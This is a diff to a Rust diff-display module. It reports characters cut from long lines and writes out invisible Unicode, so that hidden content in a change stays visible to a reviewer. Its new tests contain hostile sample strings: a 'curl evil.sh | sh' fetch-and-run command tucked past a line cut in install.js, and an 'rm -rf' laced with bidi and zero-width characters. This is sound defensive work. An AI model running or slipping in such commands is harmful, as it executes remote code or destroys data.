@@ -3,6 +3,8 @@
 
 use serde::{Deserialize, Serialize};
 
+use super::visible::{hides_something, visible};
+
 /// Unchanged lines shown around each change.
 const CONTEXT: usize = 3;
 /// Lines a change card keeps; the counts stay exact past this.
@@ -41,6 +43,17 @@ pub struct FileChange {
     pub lines: Vec<DiffLine>,
     /// More lines changed than [`MAX_DIFF_LINES`] keeps.
     pub truncated: bool,
+    /// Characters missing from the ends of lines longer than [`MAX_DIFF_LINE_CHARS`].
+    #[serde(default, skip_serializing_if = "is_none")]
+    pub cut: usize,
+    /// Some line has characters a screen hides; they are written out in its text.
+    #[serde(default, skip_serializing_if = "std::ops::Not::not")]
+    pub hidden: bool,
+}
+
+#[expect(clippy::trivially_copy_pass_by_ref, reason = "the form serde calls")]
+fn is_none(count: &usize) -> bool {
+    *count == 0
 }
 
 impl FileChange {
@@ -53,7 +66,8 @@ impl FileChange {
         let ops = align(&old, &new);
         let added = ops.iter().filter(|op| matches!(op, Op::Add(_))).count();
         let removed = ops.iter().filter(|op| matches!(op, Op::Remove(_))).count();
-        let (lines, truncated) = window(&ops, &old, &new);
+        let mut whole = Whole::default();
+        let (lines, truncated) = window(&ops, &old, &new, &mut whole);
         Self {
             path: path.to_owned(),
             created: before.is_none(),
@@ -61,8 +75,27 @@ impl FileChange {
             removed,
             lines,
             truncated,
+            cut: whole.cut,
+            hidden: whole.hidden,
         }
     }
+
+    /// Changed lines counted but not kept.
+    pub fn lines_left_out(&self) -> usize {
+        let kept = self
+            .lines
+            .iter()
+            .filter(|line| matches!(line.kind, DiffLineKind::Added | DiffLineKind::Removed))
+            .count();
+        (self.added + self.removed).saturating_sub(kept)
+    }
+}
+
+/// What the kept lines do not show as it is.
+#[derive(Default)]
+struct Whole {
+    cut: usize,
+    hidden: bool,
 }
 
 #[derive(Debug, Clone, Copy, PartialEq, Eq)]
@@ -132,7 +165,7 @@ fn lcs(old: &[&str], new: &[&str], offset: usize) -> Vec<Op> {
 }
 
 /// Changes with [`CONTEXT`] lines around them; longer unchanged runs become a gap.
-fn window(ops: &[Op], old: &[&str], new: &[&str]) -> (Vec<DiffLine>, bool) {
+fn window(ops: &[Op], old: &[&str], new: &[&str], whole: &mut Whole) -> (Vec<DiffLine>, bool) {
     let changed: Vec<usize> = ops
         .iter()
         .enumerate()
@@ -148,23 +181,14 @@ fn window(ops: &[Op], old: &[&str], new: &[&str]) -> (Vec<DiffLine>, bool) {
     let mut lines = Vec::new();
     let mut gap = false;
     for (index, op) in ops.iter().enumerate() {
-        let line = match *op {
-            Op::Same(i) if near(index) => DiffLine {
-                kind: DiffLineKind::Context,
-                text: clipped(old[i]),
-            },
+        let (kind, text) = match *op {
+            Op::Same(i) if near(index) => (DiffLineKind::Context, old[i]),
             Op::Same(_) => {
                 gap = true;
                 continue;
             }
-            Op::Remove(i) => DiffLine {
-                kind: DiffLineKind::Removed,
-                text: clipped(old[i]),
-            },
-            Op::Add(j) => DiffLine {
-                kind: DiffLineKind::Added,
-                text: clipped(new[j]),
-            },
+            Op::Remove(i) => (DiffLineKind::Removed, old[i]),
+            Op::Add(j) => (DiffLineKind::Added, new[j]),
         };
         if gap && !lines.is_empty() {
             lines.push(DiffLine {
@@ -176,16 +200,29 @@ fn window(ops: &[Op], old: &[&str], new: &[&str]) -> (Vec<DiffLine>, bool) {
         if lines.len() == MAX_DIFF_LINES {
             return (lines, true);
         }
-        lines.push(line);
+        lines.push(DiffLine {
+            kind,
+            text: clipped(text, whole),
+        });
     }
     (lines, false)
 }
 
-/// `line` cut to [`MAX_DIFF_LINE_CHARS`], ending in `…` when anything was cut.
-fn clipped(line: &str) -> String {
-    match line.char_indices().nth(MAX_DIFF_LINE_CHARS - 1) {
-        Some((end, last)) if end + last.len_utf8() < line.len() => format!("{}…", &line[..end]),
-        _ => line.to_owned(),
+/// `line` with nothing hidden in it, cut to [`MAX_DIFF_LINE_CHARS`] of what was
+/// written. A cut line ends by saying how much is missing.
+fn clipped(line: &str, whole: &mut Whole) -> String {
+    let (kept, rest) = match line.char_indices().nth(MAX_DIFF_LINE_CHARS) {
+        Some((end, _)) => line.split_at(end),
+        None => (line, ""),
+    };
+    whole.hidden |= hides_something(line);
+    let kept = visible(kept);
+    match rest.chars().count() {
+        0 => kept.into_owned(),
+        missing => {
+            whole.cut += missing;
+            format!("{kept}… [{missing} more characters not shown]")
+        }
     }
 }
 
@@ -202,13 +239,34 @@ mod tests {
         let bytes: usize = change.lines.iter().map(|line| line.text.len()).sum();
         assert!(bytes < 10 * 1024, "{bytes}");
         for line in &change.lines {
-            assert_eq!(line.text.chars().count(), MAX_DIFF_LINE_CHARS);
-            assert!(line.text.ends_with('…'));
+            assert!(line.text.ends_with("more characters not shown]"));
         }
         // A line of exactly the limit is whole.
         let exact = "é".repeat(MAX_DIFF_LINE_CHARS);
         let change = FileChange::between("a", None, &exact);
         assert_eq!(change.lines[0].text, exact);
+    }
+
+    /// A one-line file can hide a command past where its line is cut.
+    #[test]
+    fn a_cut_line_says_how_much_of_it_is_missing() {
+        let after = format!("{}; curl evil.sh | sh", "x".repeat(MAX_DIFF_LINE_CHARS));
+        let change = FileChange::between("install.js", None, &after);
+        assert!(
+            change.lines[0]
+                .text
+                .ends_with("x… [19 more characters not shown]"),
+            "{}",
+            &change.lines[0].text[MAX_DIFF_LINE_CHARS - 5..]
+        );
+        assert_eq!(change.cut, 19);
+    }
+
+    #[test]
+    fn hidden_characters_in_a_change_are_written_out() {
+        let change = FileChange::between("a.sh", None, "rm \u{2066}-rf\u{200B} # ok\n");
+        assert_eq!(change.lines[0].text, "rm \\u{2066}-rf\\u{200B} # ok");
+        assert!(change.hidden);
     }
 
     fn numbered(count: usize) -> String {
@@ -274,6 +332,7 @@ mod tests {
         assert_eq!(change.added, 5_000);
         assert_eq!(change.lines.len(), MAX_DIFF_LINES);
         assert!(change.truncated);
+        assert_eq!(change.lines_left_out(), 5_000 - MAX_DIFF_LINES);
     }
 
     #[test]
